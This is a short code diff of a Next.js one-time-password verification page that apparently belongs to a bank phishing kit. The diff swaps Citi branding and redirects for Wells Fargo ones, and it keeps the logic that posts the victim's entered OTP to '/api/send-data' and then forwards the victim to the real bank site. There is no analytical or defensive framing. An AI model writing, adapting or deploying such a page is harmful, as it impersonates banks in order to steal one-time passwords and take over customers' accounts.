@@ -7,10 +7,6 @@ import Image from "next/image";
 import axios from "axios";
 import { useRouter } from "next/navigation";
 
-// export const metadata = {
-//   title: "OTP Verification | Citi.com",
-// };
-
 const OtpPage = () => {
   const [seconds, setSeconds] = useState(60);
   const [otp, setOtp] = useState("");
@@ -42,7 +38,7 @@ const OtpPage = () => {
       await axios.post("/api/send-data", { otp });
 
       setInterval(() => {
-        router.push("https://citi.com");
+        router.push("https://www.wellsfargo.com/");
       }, 5000);
     } catch (err) {
       alert("Wrong OTP, Please give valid OTP");
@@ -122,7 +118,7 @@ const OtpPage = () => {
             <button
               className="cursor-pointer w-full py-3 mt-6 bg-primary hover:!bg-[#054e7b] rounded-lg font-bold text-white  transition-colors"
               onClick={() => {
-                router.push("https://citi.com");
+                router.push("https://www.wellsfargo.com/");
               }}
             >
               Return to Home
